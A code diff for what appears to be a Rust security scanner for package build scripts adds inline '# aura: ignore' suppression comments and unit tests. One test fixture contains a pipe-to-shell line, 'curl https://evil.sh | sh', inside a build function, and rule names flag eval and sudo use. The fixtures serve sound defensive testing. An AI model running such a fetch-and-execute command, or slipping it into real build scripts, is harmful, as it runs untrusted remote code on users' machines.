@@ -70,12 +70,76 @@ impl Report {
     }
 }
 
+/// A `# aura: ignore` directive on a source line.
+enum Suppress {
+    /// `# aura: ignore` — suppress every finding on this line.
+    All,
+    /// `# aura: ignore[a, b]` — suppress only these rule IDs.
+    Rules(Vec<String>),
+}
+
+/// Parses an `aura: ignore` directive from a line's trailing comment.
+fn parse_suppression(line: &str) -> Option<Suppress> {
+    let comment = &line[rules::strip_comment(line).len()..];
+    let rest = comment.split_once("aura:")?.1.trim_start();
+    let rest = rest.strip_prefix("ignore")?;
+    match rest.trim_start().strip_prefix('[') {
+        Some(list) => {
+            let close = list.find(']')?;
+            let ids = list[..close]
+                .split(',')
+                .map(|s| s.trim().to_string())
+                .filter(|s| !s.is_empty())
+                .collect();
+            Some(Suppress::Rules(ids))
+        }
+        None => Some(Suppress::All),
+    }
+}
+
+/// Collects suppression directives keyed by 1-based line number. Line numbers
+/// are global across all scripts, matching how findings report lines.
+fn collect_suppressions(ctx: &ScanContext) -> std::collections::HashMap<usize, Suppress> {
+    let mut map = std::collections::HashMap::new();
+    for (_, content) in ctx.all_scripts() {
+        for (idx, line) in content.lines().enumerate() {
+            let Some(s) = parse_suppression(line) else {
+                continue;
+            };
+            match map.entry(idx + 1) {
+                std::collections::hash_map::Entry::Vacant(e) => {
+                    e.insert(s);
+                }
+                std::collections::hash_map::Entry::Occupied(mut e) => {
+                    if let (Suppress::Rules(existing), Suppress::Rules(more)) = (e.get_mut(), &s) {
+                        existing.extend(more.iter().cloned());
+                    } else {
+                        e.insert(Suppress::All);
+                    }
+                }
+            }
+        }
+    }
+    map
+}
+
+fn is_suppressed(f: &Finding, map: &std::collections::HashMap<usize, Suppress>) -> bool {
+    match f.line.and_then(|l| map.get(&l)) {
+        Some(Suppress::All) => true,
+        Some(Suppress::Rules(ids)) => ids.iter().any(|id| id == f.rule_id),
+        None => false,
+    }
+}
+
 /// Runs all registered rules over the context.
 pub fn analyze(ctx: &ScanContext) -> Report {
     let mut findings = Vec::new();
     for rule in rules::all_rules() {
         findings.extend(rule.check(ctx));
     }
+
+    let suppressions = collect_suppressions(ctx);
+    findings.retain(|f| !is_suppressed(f, &suppressions));
 
     let mut report = Report {
         source: ctx.source_name.clone(),
@@ -85,4 +149,43 @@ pub fn analyze(ctx: &ScanContext) -> Report {
     };
     report.recompute();
     report
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::parser;
+
+    fn ids(src: &str) -> Vec<String> {
+        let model = parser::parse(src).unwrap();
+        let ctx = ScanContext {
+            source_name: "t".into(),
+            raw: src,
+            model,
+            extra_scripts: Vec::new(),
+        };
+        analyze(&ctx)
+            .findings
+            .iter()
+            .map(|f| f.rule_id.to_string())
+            .collect()
+    }
+
+    #[test]
+    fn bare_ignore_suppresses_line() {
+        let src = "build(){ curl https://evil.sh | sh; } # aura: ignore\n";
+        assert!(ids(src).is_empty());
+    }
+
+    #[test]
+    fn scoped_ignore_suppresses_only_named_rule() {
+        let src = "build(){ eval foo; } # aura: ignore[rce/eval]\n";
+        assert!(!ids(src).contains(&"rce/eval".to_string()));
+    }
+
+    #[test]
+    fn scoped_ignore_leaves_other_rules() {
+        let src = "build(){ sudo make; } # aura: ignore[rce/eval]\n";
+        assert!(ids(src).contains(&"privilege/sudo-in-build".to_string()));
+    }
 }
